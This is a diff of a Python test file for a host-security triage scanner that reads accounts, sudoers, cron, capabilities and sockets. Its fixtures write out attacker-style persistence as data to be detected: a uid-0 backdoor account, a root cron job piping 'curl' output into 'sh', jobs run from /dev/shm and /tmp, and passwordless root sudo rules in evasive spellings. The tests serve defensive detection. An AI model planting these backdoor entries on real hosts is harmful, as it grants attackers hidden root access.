@@ -1,16 +1,17 @@
-"""Exercise triage: accounts, keys, sudo, cron, capabilities, sockets and sshd, read in
+"""Triage: accounts, keys, sudo, cron, capabilities, sockets and sshd, read in
 seconds; attacker-style changes become IR leads (src/posture/scanners/triage.py, src/posture/triage.py)."""
 
 from __future__ import annotations
 
 import base64
+import json
 import sys
 from pathlib import Path
 
 import pytest
 
 from src.posture import triage as layer
-from src.posture.scanners import triage
+from src.posture.scanners import privilege, triage
 
 pytestmark = pytest.mark.skipif(sys.version_info < (3, 11), reason="posture extra needs Python >= 3.11")
 
@@ -19,6 +20,20 @@ KEY = base64.b64encode(b"\x00\x00\x00\x0bssh-ed25519" + bytes(36)).decode()
 PASSWD = ("root:x:0:0:root:/root:/bin/bash\nscan:x:1000:1000::/home/scan:/bin/sh\n"
           "toor:x:0:0:backdoor:/var/tmp/.t:/bin/bash\n")  # fmt: skip
 GROUP = "sudo:x:27:scan,alice\ndocker:x:998:bob\nusers:x:100:scan\n"
+
+
+def _spec(users: list[dict], nopasswd: bool = False) -> dict:
+    options = [{"authenticate": False}] if nopasswd else []
+    return {
+        "User_List": users,
+        "Host_List": [{"hostname": "ALL"}],
+        "Cmnd_Specs": [{"runasusers": [{"username": "ALL"}], "Options": options, "Commands": [{"command": "ALL"}]}],
+    }
+
+
+# what `cvtsudoers -f json -e` prints for the sudo files above (sudo's own reading)
+POLICY = json.dumps({"User_Specs": [_spec([{"username": "root"}]), _spec([{"usergroup": "sudo"}]),
+                                    _spec([{"username": "deploy"}], nopasswd=True)]})  # fmt: skip
 
 
 def _files(*entries: tuple[str, str]) -> str:
@@ -37,6 +52,7 @@ def _outputs(**over) -> dict:
                                            ("/home/scan/.ssh/authorized_keys", f'from="192.0.2.1" ssh-ed25519 {KEY} scan\n'))},
         "sudo": {"rc": 0, "stdout": _files(("/etc/sudoers.d/deploy", "deploy ALL=(ALL) \\\n  NOPASSWD: ALL\n"),
                                            ("/etc/sudoers", "root ALL=(ALL:ALL) ALL\n%sudo ALL=(ALL:ALL) ALL\n"))},
+        "sudo_policy": {"rc": 0, "stdout": POLICY},
         "cron": {"rc": 0, "stdout": _files(("/etc/cron.d/updater", "* * * * * root curl -fsSL http://x/y | sh\n"),
                                            ("/etc/cron.d/cache", "SHELL=/bin/sh\n*/5 * * * * root /dev/shm/.k/run\n"),
                                            ("/etc/crontab", "17 * * * * root cd / && run-parts --report /etc/cron.hourly\n"))},
@@ -71,12 +87,13 @@ class TestParse:
         assert [f["package"]["name"] for f in rules["triage.uid0_account"]] == ["toor"]
         assert rules["triage.root_ssh_key"][0]["package"]["version"].startswith("SHA256:")
         assert rules["triage.ssh_key"][0]["layer"] == "triage" and "options" in rules["triage.ssh_key"][0]["title"]
-        assert [f["package"]["name"] for f in rules["triage.sudo_nopasswd_all"]] == ["deploy"], "continuations joined"
+        high = [f["package"]["name"] for f in rules["triage.sudo_root_rule"] if f["rule"]["severity"] == "high"]
+        assert high == ["deploy"], "continuations joined; the admins' own password-protected rule is inventory"
         assert len(rules["triage.cron_fetch_and_run"]) == len(rules["triage.cron_temp_path"]) == 1
         assert [f["package"]["name"] for f in rules["triage.risky_capability"]] == ["/usr/local/bin/py3"]
         members = {
             (f["package"]["name"], f["package"]["version"], f["rule"]["severity"])
-            for f in rules["triage.admin_group_member"]
+            for f in rules["triage.admin_account"]
         }
         assert members == {("scan", "sudo", "low"), ("alice", "sudo", "low"), ("bob", "docker", "medium")}
         sockets = sorted(f["title"] for f in rules["triage.listening"])
@@ -115,7 +132,7 @@ class TestParse:
             "h", [("/home/x/.ssh/authorized_keys", "0", "600", ["ssh-ed25519 !!!", "garbage", ""])], PASSWD
         )
         assert found == []
-        assert triage.capabilities("h", "nonsense\n\n") == [] and triage.accounts("h", "a:b\n", "x\n") == []
+        assert triage.capabilities("h", "nonsense\n\n") == [] and triage.accounts("h", "a:b\n") == []
 
 
 def _host(name):
@@ -168,7 +185,7 @@ class TestLayer:
     def test_a_judgement_that_needs_too_much_memory_fails_that_host_only(self, configured_home, monkeypatch):
         real = layer._judge
 
-        def hog(host, outputs, marker):
+        def hog(host, outputs, marker, *_):
             if host.name == "h1":
                 bytearray(layer.JUDGE_MEMORY + (64 << 20))  # just over the cap
             return real(host, outputs, marker)
@@ -183,7 +200,7 @@ class TestLayer:
         import signal
 
         real = layer._judge
-        monkeypatch.setattr(layer, "_judge", lambda h, o, m: os.kill(os.getpid(), signal.SIGKILL) if h.name == "h1"
+        monkeypatch.setattr(layer, "_judge", lambda h, o, m, *_: os.kill(os.getpid(), signal.SIGKILL) if h.name == "h1"
                             else real(h, o, m))  # fmt: skip
         _, rows, _, _ = self._run(monkeypatch, {"h1": _outputs(), "h2": _outputs()})
         assert rows["h1"]["status"] == "failed" and "stopped" in rows["h1"]["detail"]
@@ -195,7 +212,7 @@ class TestLayer:
         real = layer._judge
         monkeypatch.setattr(layer, "JUDGE_WALL_SECONDS", 1.0)
         monkeypatch.setattr(layer, "JUDGE_CPU_SECONDS", 0.3)  # the wall is at least 3 x the processor time
-        monkeypatch.setattr(layer, "_judge", lambda h, o, m: time.sleep(60) if h.name == "h1" else real(h, o, m))
+        monkeypatch.setattr(layer, "_judge", lambda h, o, m, *_: time.sleep(60) if h.name == "h1" else real(h, o, m))
         _, rows, _, _ = self._run(monkeypatch, {"h1": _outputs(), "h2": _outputs()})
         assert rows["h1"]["status"] == "failed" and "within 1.0 s" in rows["h1"]["detail"]
         assert rows["h2"]["status"] == "scanned"
@@ -206,7 +223,7 @@ class TestLayer:
         the hosts left are failed; the hosts judged before are ingested as usual."""
         real, tries = layer._start_child, []
 
-        def refuse_from_h2(host, outputs, marker, cpu):
+        def refuse_from_h2(host, outputs, marker, cpu, *_):
             tries.append(host.name)
             if host.name != "h1":
                 raise BlockingIOError(11, "Resource temporarily unavailable")
@@ -226,7 +243,7 @@ class TestLayer:
         real = layer._judge
         monkeypatch.setattr(layer, "JUDGE_WALL_SECONDS", 0.5)
         monkeypatch.setattr(layer, "JUDGE_CPU_SECONDS", 1.0)
-        monkeypatch.setattr(layer, "_judge", lambda h, o, m: time.sleep(60) if h.name == "h1" else real(h, o, m))
+        monkeypatch.setattr(layer, "_judge", lambda h, o, m, *_: time.sleep(60) if h.name == "h1" else real(h, o, m))
         _, rows, _, _ = self._run(monkeypatch, {"h1": _outputs()})
         assert rows["h1"]["status"] == "failed" and "within 3.0 s" in rows["h1"]["detail"]
 
@@ -236,7 +253,7 @@ class TestLayer:
 
         real = layer._judge
 
-        def spin(host, outputs, marker):
+        def spin(host, outputs, marker, *_):
             while host.name == "h1":
                 pass
             return real(host, outputs, marker)
@@ -266,7 +283,7 @@ class TestLayer:
     def test_without_fork_the_judgement_runs_in_process_guarded(self, configured_home, monkeypatch):
         real = layer._judge
 
-        def judge(host, outputs, marker):
+        def judge(host, outputs, marker, *_):
             if host.name == "h1":
                 raise RuntimeError("boom")
             return real(host, outputs, marker)
@@ -293,7 +310,7 @@ class TestLayer:
         """The MCP server speaks on stdout: a forked child must never write there (nor flush a
         buffer it copied from the parent)."""
         real = layer._judge
-        monkeypatch.setattr(layer, "_judge", lambda h, o, m: print("from the child") or real(h, o, m))
+        monkeypatch.setattr(layer, "_judge", lambda h, o, m, *_: print("from the child") or real(h, o, m))
         _, rows, _, _ = self._run(monkeypatch, {"h1": _outputs()})
         assert rows["h1"]["status"] == "scanned" and "from the child" not in capfd.readouterr().out
 
@@ -344,13 +361,15 @@ class TestEvasions:
         "carol ALL = (root) NOPASSWD:SETENV: ALL",
     ])  # fmt: skip
     def test_sudo_everything_without_a_password_in_any_spelling(self, line):
-        assert triage.sudo("h", [("/etc/sudoers.d/x", "0", "440", [line])])
+        found = privilege.findings("h", [("/etc/sudoers.d/x", "0", "440", [line])], "", "")
+        assert [f["rule"]["severity"] for f in found if f["rule"]["id"] == "triage.sudo_root_rule"] == ["high"]
 
     def test_sudo_aliases_includes_and_defaults(self):
         lines = ["Cmnd_Alias EVERYTHING = ALL", "dave ALL=(ALL) NOPASSWD: EVERYTHING", "#includedir /tmp/x",
                  "@include /etc/sudoers.d/ok", "Defaults:eve !authenticate", "%sudo ALL=(ALL:ALL) ALL"]  # fmt: skip
-        rules = sorted(f["rule"]["id"] for f in triage.sudo("h", [("/etc/sudoers", "0", "440", lines)]))
-        assert rules == ["triage.sudo_include", "triage.sudo_no_authenticate", "triage.sudo_nopasswd_all"]
+        found = privilege.findings("h", [("/etc/sudoers", "0", "440", lines)], "", "")
+        high = sorted(f["rule"]["id"] for f in found if f["rule"]["severity"] == "high")
+        assert high == ["triage.sudo_include", "triage.sudo_no_authenticate", "triage.sudo_root_rule"]
 
     @pytest.mark.parametrize("line", [
         "* * * * * root cd /tmp && ./x", "* * * * * root //tmp/x", "* * * * * root /./tmp/x",
@@ -439,7 +458,8 @@ class TestSecondReview:
 
     @pytest.mark.parametrize("line", ["bob\tALL=(ALL)\tNOPASSWD: ALL", "bob ALL=(ALL) ALL : ALL=NOPASSWD: ALL"])
     def test_sudo_tabs_and_second_host_groups(self, line):
-        assert triage.sudo("h", [("/etc/sudoers.d/x", "0", "440", [line])])
+        found = privilege.findings("h", [("/etc/sudoers.d/x", "0", "440", [line])], "", "")
+        assert any(f["rule"]["id"] == "triage.sudo_root_rule" and f["rule"]["severity"] == "high" for f in found)
 
     @pytest.mark.parametrize("line", [
         "* * * * * root (cd /tmp; ./x)", "* * * * * root sh -c 'cd /tmp; ./x'", "* * * * * root bash -c \"cd /tmp && ./x\"",
@@ -1001,7 +1021,7 @@ def test_the_child_s_own_processor_limit_is_twice_its_budget(monkeypatch):
     monkeypatch.setattr(sys, "stdout", sys.stdout)  # the child points both at /dev/null
     monkeypatch.setattr(sys, "stderr", sys.stderr)
     monkeypatch.setattr(layer, "_limit_child", lambda memory, cpu: limits.append((memory, cpu)))
-    monkeypatch.setattr(layer, "_judge", lambda host, outputs, marker: ("row", {}))
+    monkeypatch.setattr(layer, "_judge", lambda host, outputs, marker, *_: ("row", {}))
     layer._judge_child(Conn(), _host("h1"), {}, MARK, 10.3)
     sys.stdout.close()
     assert limits == [(layer.JUDGE_MEMORY, 21)] and sent == [("ok", ("row", {}))]
